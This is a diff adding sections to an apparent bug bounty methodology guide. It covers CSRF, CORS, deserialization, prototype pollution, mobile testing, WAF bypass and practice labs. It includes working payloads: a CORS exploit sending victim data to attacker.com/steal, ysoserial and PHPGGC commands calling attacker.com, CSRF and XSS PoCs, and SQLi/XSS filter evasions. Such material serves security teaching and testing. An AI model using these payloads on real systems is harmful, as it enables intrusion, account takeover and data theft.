@@ -19,10 +19,15 @@
 3. [Subdomain & Asset Enumeration](#3-subdomain--asset-enumeration)
 4. [Web Application Testing](#4-web-application-testing)
 5. [Vulnerability Classes](#5-vulnerability-classes)
+   - 5.1 XSS · 5.2 SQLi · 5.3 SSRF · 5.4 IDOR · 5.5 XXE
+   - 5.6 Open Redirect · 5.7 SSTI · 5.8 Auth/JWT · 5.9 Path Traversal · 5.10 RCE
+   - 5.11 CSRF · 5.12 CORS · 5.13 Deserialization · 5.14 Prototype Pollution
 6. [API & Mobile Testing](#6-api--mobile-testing)
 7. [Business Logic Flaws](#7-business-logic-flaws)
 8. [Reporting](#8-reporting)
 9. [Tools Reference](#9-tools-reference)
+10. [WAF Bypass Techniques](#10-waf-bypass-techniques)
+11. [Resources & Practice](#11-resources--practice)
 
 ---
 
@@ -812,6 +817,257 @@ $(id)
 
 ---
 
+### 5.11 Cross-Site Request Forgery (CSRF)
+
+```
+ Victim is logged in to bank.com
+      │
+      └─▶ Visits attacker page containing:
+          <form action="https://bank.com/transfer" method="POST">
+            <input name="to"     value="attacker_account">
+            <input name="amount" value="5000">
+          </form>
+          <script>document.forms[0].submit()</script>
+      │
+      └─▶ Browser auto-sends request WITH victim's cookies
+          Bank executes transfer — victim never clicked anything
+```
+
+**Detection Checklist:**
+```
+☐ State-changing requests (POST/PUT/DELETE/PATCH)
+☐ No CSRF token in request body or header
+☐ CSRF token present but not validated server-side
+☐ Token tied to session but not to specific action
+☐ SameSite cookie attribute absent or set to "None"
+☐ CORS misconfiguration allowing credentialed cross-origin requests
+```
+
+**Bypass Techniques:**
+```
+1. Token in URL (leaks via Referer):
+   POST /transfer?csrf=<token>
+
+2. Token not tied to session:
+   Capture your token → use in another user's request
+
+3. Method override:
+   POST → GET with _method=POST (some frameworks)
+
+4. Content-Type swap:
+   application/json → text/plain (bypasses CORS preflight)
+   application/json → application/x-www-form-urlencoded
+
+5. Referer bypass:
+   Add target domain as subdirectory: http://attacker.com/bank.com
+   Remove Referer header entirely via <meta name="referrer" content="no-referrer">
+```
+
+**PoC Template:**
+```html
+<!-- Host on attacker.com, send link to victim -->
+<html>
+  <body onload="document.forms[0].submit()">
+    <form action="https://target.com/api/change-email" method="POST">
+      <input type="hidden" name="email" value="attacker@evil.com">
+    </form>
+  </body>
+</html>
+```
+
+**Common Tools:**
+
+| Tool | Purpose | Key Command |
+|------|---------|-------------|
+| **Burp CSRF PoC** | Auto-generate HTML PoC from any request | Repeater → right-click → Engagement tools → Generate CSRF PoC |
+| **Burp Scanner** | Detect missing/weak CSRF tokens automatically | Scanner → audit active |
+| **Nuclei** | CSRF detection templates | `nuclei -l hosts.txt -tags csrf` |
+
+---
+
+### 5.12 CORS Misconfiguration
+
+```
+ Secure CORS:
+ Origin: https://evil.com  ──▶  Server checks allowlist  ──▶  BLOCKED
+
+ Misconfigured CORS:
+ Origin: https://evil.com  ──▶  Server reflects origin   ──▶  ALLOWED
+   + Access-Control-Allow-Credentials: true
+   ──▶  Attacker JS reads victim's authenticated response
+```
+
+**Vulnerable Response Headers:**
+```http
+Access-Control-Allow-Origin: https://evil.com   ← reflects attacker origin
+Access-Control-Allow-Credentials: true          ← sends cookies cross-origin
+```
+
+**Testing:**
+```bash
+# Send request with arbitrary Origin, check if reflected
+curl -s -I https://target.com/api/user \
+  -H "Origin: https://evil.com" \
+  -H "Cookie: session=victim_token" | grep -i "access-control"
+
+# Null origin (sandbox bypass)
+curl -s -I https://target.com/api/user \
+  -H "Origin: null" | grep -i "access-control"
+
+# Subdomain trust abuse
+curl -s -I https://target.com/api/user \
+  -H "Origin: https://evil.target.com" | grep -i "access-control"
+```
+
+**Exploit PoC (reads victim's private data):**
+```javascript
+// Hosted on attacker.com
+fetch('https://target.com/api/account', {credentials: 'include'})
+  .then(r => r.text())
+  .then(d => fetch('https://attacker.com/steal?d=' + btoa(d)));
+```
+
+**Common Tools:**
+
+| Tool | Purpose | Key Command |
+|------|---------|-------------|
+| **corsy** | Automated CORS misconfiguration scanner | `python3 corsy.py -u https://target.com` |
+| **Burp Repeater** | Manually test Origin reflection + credentials flag | Add/change `Origin:` header, inspect response |
+| **Nuclei** | CORS template scanning | `nuclei -l hosts.txt -tags cors` |
+
+---
+
+### 5.13 Insecure Deserialization
+
+```
+ Serialized object (user-controlled):
+ ┌────────────────────────────────────────┐
+ │  O:4:"User":2:{s:4:"name";s:3:"Bob";  │
+ │              s:4:"role";s:4:"user";}   │  ← PHP serialized
+ └────────────────────────────────────────┘
+          │
+          ▼  attacker modifies role
+ ┌────────────────────────────────────────┐
+ │  O:4:"User":2:{s:4:"name";s:3:"Bob";  │
+ │              s:4:"role";s:5:"admin";}  │  ← privilege escalation
+ └────────────────────────────────────────┘
+
+ Gadget chain attack: malicious object triggers RCE
+ during deserialization before any code runs
+```
+
+**Where to Look:**
+```
+- Cookies containing serialized objects (base64-encoded blobs)
+- Hidden form fields with serialized data
+- API request/response bodies
+- Custom session mechanisms
+- Java: base64 starting with rO0AB (aced 0005 decoded)
+- PHP:  O:, a:, s:, i: prefixes
+- Python: pickle (starts with \x80\x04)
+- .NET: AAEAAAD or ViewState parameter
+```
+
+**Java Gadget Chains (ysoserial):**
+```bash
+# Generate payload for commons-collections gadget
+java -jar ysoserial.jar CommonsCollections6 "curl attacker.com/`id`" | base64
+
+# Common gadget chains to try
+CommonsCollections1, CommonsCollections3, CommonsCollections6
+Spring1, Spring2
+Groovy1
+JRMPClient  ← for OOB detection
+```
+
+**PHP Deserialization:**
+```php
+// If application unserializes user input:
+// Craft object with __destruct() or __wakeup() magic method
+// Use PHPGGC to generate gadget chains
+php phpggc Laravel/RCE1 system 'id'
+php phpggc Symfony/RCE4 exec 'curl attacker.com'
+```
+
+**Detection:**
+```bash
+# Send ysoserial JRMPClient payload → watch for DNS/HTTP callback
+java -jar ysoserial.jar JRMPClient "attacker.com:1099" | base64 -w0
+
+# Nuclei Java deserialization detection
+nuclei -l hosts.txt -tags deserialization,java
+```
+
+**Common Tools:**
+
+| Tool | Purpose | Key Command |
+|------|---------|-------------|
+| **ysoserial** | Java gadget chain payload generator | `java -jar ysoserial.jar <gadget> "<cmd>"` |
+| **PHPGGC** | PHP deserialization gadget chain generator | `php phpggc -l` to list chains |
+| **Burp Deserialization Scanner** | Detect Java deserialization endpoints | Burp extension → scan request |
+| **interactsh** | Capture OOB callbacks from blind payloads | Use DNS callback URL in JRMPClient payload |
+| **Nuclei** | Deserialization detection templates | `nuclei -l hosts.txt -tags deserialization` |
+
+---
+
+### 5.14 Prototype Pollution
+
+```
+ JavaScript Object Inheritance:
+ Every object inherits from Object.prototype
+
+ Pollution Attack:
+ merge(target, {"__proto__": {"admin": true}})
+                     │
+                     ▼
+ All objects now have .admin === true
+ {} .admin  →  true   ← any empty object is now admin!
+```
+
+**Detection Payloads:**
+```javascript
+// In JSON body — look for reflected property or behavior change
+{"__proto__": {"polluted": "yes"}}
+{"constructor": {"prototype": {"polluted": "yes"}}}
+
+// In URL query params (client-side)
+?__proto__[polluted]=yes
+?constructor[prototype][polluted]=yes
+
+// Verify in browser console after submission
+({}).polluted  // should return "yes" if vulnerable
+```
+
+**Server-Side Prototype Pollution (SSPP) → RCE:**
+```javascript
+// If server uses lodash merge, defaults, or similar:
+{"__proto__": {"shell": "node", "NODE_OPTIONS": "--require /proc/self/environ"}}
+
+// Override JSON spaces for blind detection (causes JSON indentation to change):
+{"__proto__": {"json spaces": 10}}
+// Compare response body whitespace before and after
+```
+
+**Client-Side Impact:**
+```javascript
+// XSS via polluted sink
+{"__proto__": {"innerHTML": "<img src=x onerror=alert(1)>"}}
+
+// DOM clobbering via pollution
+{"__proto__": {"src": "//attacker.com/evil.js"}}
+```
+
+**Common Tools:**
+
+| Tool | Purpose | Key Command |
+|------|---------|-------------|
+| **ppfuzz** | Automated prototype pollution fuzzer | `ppfuzz -l urls.txt` |
+| **Burp Suite** | Manual `__proto__` injection in JSON bodies | Repeater → modify JSON, observe behavior change |
+| **server-side-prototype-pollution** | Burp extension for SSPP scanning | Burp BApp Store → install and run active scan |
+| **Nuclei** | Prototype pollution templates | `nuclei -l hosts.txt -tags prototype-pollution` |
+
+---
+
 ## 6. API & Mobile Testing
 
 ### REST API Testing
@@ -853,6 +1109,98 @@ $(id)
 # Alias attack
 { a: login(pass:"1") b: login(pass:"2") c: login(pass:"3") }
 ```
+
+### Mobile Testing
+
+```
+ Android Attack Surface:      iOS Attack Surface:
+ ┌──────────────────────┐     ┌──────────────────────┐
+ │ APK (reversible)     │     │ IPA (extractable)    │
+ │ AndroidManifest.xml  │     │ Info.plist           │
+ │ Exported Activities  │     │ ATS exceptions       │
+ │ Deeplinks            │     │ URL schemes          │
+ │ Content Providers    │     │ Keychain storage     │
+ │ Broadcast Receivers  │     │ NSUserDefaults       │
+ │ Shared Preferences   │     │ Pasteboard leaks     │
+ │ SQLite DBs           │     │ Binary protections   │
+ └──────────────────────┘     └──────────────────────┘
+```
+
+**Android Testing Workflow:**
+
+```bash
+# 1. Decompile APK
+apktool d target.apk -o ./decompiled
+jadx-gui target.apk          # decompile to Java source
+
+# 2. Grep for secrets in source
+grep -r "api_key\|secret\|password\|token" ./decompiled
+grep -r "http://" ./decompiled   # hardcoded URLs
+
+# 3. Check manifest for exported components
+grep -i "exported=\"true\"\|android:exported" decompiled/AndroidManifest.xml
+
+# 4. Install and intercept traffic
+adb install target.apk
+# Set Burp proxy on device, install Burp CA cert
+# For SSL pinning bypass:
+frida -U -f com.target.app -l ssl-pinning-bypass.js
+
+# 5. Dynamic analysis
+adb logcat | grep -i "error\|secret\|token\|password"
+adb shell run-as com.target.app ls /data/data/com.target.app/
+```
+
+**iOS Testing Workflow:**
+
+```bash
+# 1. Extract IPA (from jailbroken device or decrypted)
+frida-ios-dump com.target.app    # dump from device
+
+# 2. Static analysis
+unzip target.ipa
+strings Payload/Target.app/Target | grep -i "key\|secret\|api\|token"
+plutil -p Payload/Target.app/Info.plist | grep -i "http\|key"
+
+# 3. Runtime analysis (Frida)
+frida -U -f com.target.app --no-pause -l bypass-jailbreak.js
+# Hook methods, inspect arguments
+
+# 4. Traffic interception
+# Trust Burp cert in iOS Settings → General → About → Cert Trust
+# SSL kill switch 2 for pinning bypass
+```
+
+**Certificate Pinning Bypass (both platforms):**
+
+```javascript
+// Frida script (ssl-pinning-bypass.js) — universal pattern
+Java.perform(function() {
+  var TrustManager = Java.use('javax.net.ssl.X509TrustManager');
+  // Override checkClientTrusted / checkServerTrusted to do nothing
+});
+
+// Also try: objection, apk-mitm (repacks APK with disabled pinning)
+```
+
+```bash
+# apk-mitm — easiest approach for Android
+apk-mitm target.apk           # outputs target-patched.apk
+adb install target-patched.apk
+```
+
+**Common Mobile Tools:**
+
+| Tool | Purpose |
+|------|---------|
+| **apktool** | Decompile/recompile APK |
+| **jadx / jadx-gui** | APK → readable Java source |
+| **Frida** | Dynamic instrumentation (hook functions, bypass SSL) |
+| **objection** | Frida-based runtime exploration CLI |
+| **apk-mitm** | Patch APK to disable certificate pinning |
+| **MobSF** | Automated static + dynamic analysis framework |
+| **adb** | Android debug bridge — file system, logcat, shell |
+| **Burp Suite** | Intercept mobile app traffic via proxy |
 
 ---
 
@@ -1055,6 +1403,173 @@ http:
       - type: regex
         regex:
           - "api_key[\"']?\\s*[:=]\\s*[\"']?[A-Za-z0-9]{32,}"
+```
+
+---
+
+## 10. WAF Bypass Techniques
+
+```
+ Request ──▶ WAF ──▶ Server
+              │
+              └── Signature match? Block.
+                  No match?      Pass.
+
+ Goal: craft payload that reaches the server
+       but doesn't match WAF signatures.
+```
+
+### Encoding & Obfuscation
+
+```
+URL encoding:       ' → %27     / → %2F     < → %3C
+Double URL encode:  ' → %2527   / → %252F
+HTML entities:      < → &lt;    > → &gt;    " → &quot;
+Unicode:            ' → '  / → /
+Hex encoding:       A → \x41    / → \x2F
+Case variation:     UNION → uNiOn → UnIoN
+Whitespace alts:    space → %09 (tab) %0a (newline) %0d /**/ /*!*/
+```
+
+### SQL Injection WAF Bypass
+
+```sql
+-- Whitespace replacement
+UNION/**/SELECT/**/1,2,3
+UNION%09SELECT%091,2,3
+
+-- Comment injection
+UN/**/ION SEL/**/ECT 1,2,3
+/*!UNION*/ /*!SELECT*/ 1,2,3
+
+-- Case + encoding mix
+%55nion %53elect 1,2,3     (U=55, S=53 in hex)
+
+-- Scientific notation (MySQL)
+id=1e0UNION SELECT...
+
+-- sqlmap tamper scripts
+--tamper=space2comment,between,randomcase,charencode,charunicodeencode
+```
+
+### XSS WAF Bypass
+
+```javascript
+// Tag/event variation
+<svg/onload=alert(1)>
+<body onpageshow=alert(1)>
+<details open ontoggle=alert(1)>
+<input autofocus onfocus=alert(1)>
+
+// Encoding
+<img src=x onerror=alert(1)>
+<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>
+
+// String construction
+<script>eval(atob('YWxlcnQoMSk='))</script>   // base64
+<script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>
+
+// Backtick (no parens)
+<img src=x onerror=alert`1`>
+```
+
+### Header-Based Bypass
+
+```http
+X-Originating-IP: 127.0.0.1
+X-Forwarded-For: 127.0.0.1
+X-Remote-IP: 127.0.0.1
+X-Remote-Addr: 127.0.0.1
+X-Host: 127.0.0.1
+X-Custom-IP-Authorization: 127.0.0.1
+```
+
+### Chunked Transfer / HTTP/2 Techniques
+
+```bash
+# Chunked transfer encoding can desync WAF vs server parsing
+# Send payload split across chunks
+# Use Burp HTTP Request Smuggler extension for CL.TE / TE.CL attacks
+
+# HTTP/2 cleartext (h2c) upgrade bypass
+# WAF inspects HTTP/1.1; upgrade header tunnels to h2c past it
+curl --http2 https://target.com/ -H "Upgrade: h2c"
+```
+
+### Timing & Rate Bypass
+
+```bash
+# Slow down requests to avoid rate-based WAF rules
+# Rotate IPs via X-Forwarded-For or actual proxies
+# Use Burp Intruder with delays between requests
+# Fragment payload across multiple requests (if state is kept)
+```
+
+---
+
+## 11. Resources & Practice
+
+### Practice Labs (Legal, Intentionally Vulnerable)
+
+| Resource | URL | Focus |
+|----------|-----|-------|
+| **PortSwigger Web Academy** | portswigger.net/web-security | Full web vuln coverage, free |
+| **HackTheBox** | hackthebox.com | Machines + web challenges |
+| **TryHackMe** | tryhackme.com | Guided rooms, beginner-friendly |
+| **PentesterLab** | pentesterlab.com | Web-specific, badge system |
+| **DVWA** | github.com/digininja/DVWA | Self-hosted, all difficulties |
+| **VulnHub** | vulnhub.com | Offline VM targets |
+| **OWASP WebGoat** | github.com/WebGoat/WebGoat | Self-hosted OWASP labs |
+| **Damn Vulnerable GraphQL** | github.com/dolevf/Damn-Vulnerable-GraphQL-Application | GraphQL-specific |
+
+### Bug Bounty Writeup Resources
+
+```
+HackerOne Hacktivity:     hackerone.com/hacktivity      (disclosed reports)
+Bugcrowd Crowdstream:     bugcrowd.com/crowdstream
+PentesterLand:            pentester.land/list-of-bug-bounty-writeups.html
+Medium (tag: bugbounty):  medium.com/tag/bug-bounty
+InfoSec Writeups:         infosecwriteups.com
+```
+
+### Communities
+
+```
+Discord:  Bug Bounty Hunters (largest server)
+          NahamSec Discord
+Twitter:  #bugbountytips  @NahamSec  @brutelogic  @PortSwigger
+Reddit:   r/netsec  r/bugbounty
+YouTube:  NahamSec (live recon), STÖK, InsiderPhD (beginner)
+```
+
+### Learning Path (Beginner → Intermediate → Advanced)
+
+```
+Beginner:
+  1. PortSwigger Web Academy (complete free labs)
+  2. TryHackMe — Jr Penetration Tester path
+  3. First bounties: Bugcrowd/HackerOne public programs
+     Start with low-hanging: info disclosure, open redirects
+
+Intermediate:
+  4. PentesterLab Pro — badge tracks
+  5. Read disclosed HackerOne reports for your target's stack
+  6. Build recon automation (bash pipelines, nuclei templates)
+  7. Focus on business logic — less automated competition
+
+Advanced:
+  8. Source-assisted testing (open source targets)
+  9. Custom Burp extensions / Nuclei templates
+  10. Research novel attack classes, write CVEs
+  11. Private programs (Synack, HackerOne private invites)
+```
+
+### Methodology Frameworks
+
+```
+OWASP Testing Guide (OTG):  owasp.org/www-project-web-security-testing-guide
+OWASP WSTG checklist:       github.com/OWASP/wstg
+Bug Bounty Methodology:     github.com/jhaddix/tbhm (The Bug Hunter's Methodology)
 ```
 
 ---
